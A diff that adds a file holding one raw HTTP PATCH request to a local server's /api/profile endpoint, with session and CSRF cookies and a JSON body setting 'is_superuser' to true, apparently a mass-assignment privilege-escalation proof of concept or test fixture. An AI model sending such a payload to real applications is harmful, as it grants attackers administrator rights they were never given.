@@ -1,0 +1,8 @@
+PATCH /api/profile HTTP/1.1
+Host: 127.0.0.1:8000
+X-CSRFToken: LvlLAPI0FS3kieLmGawHPZo7nCgdavdI
+Referer: http://127.0.0.1:8000/
+Cookie: csrftoken=LvlLAPI0FS3kieLmGawHPZo7nCgdavdI; sessionid=r41gonxzdiv95oq2lwe7za1f8rnzbc8d
+Content-Type: application/json
+
+{"is_superuser": true}
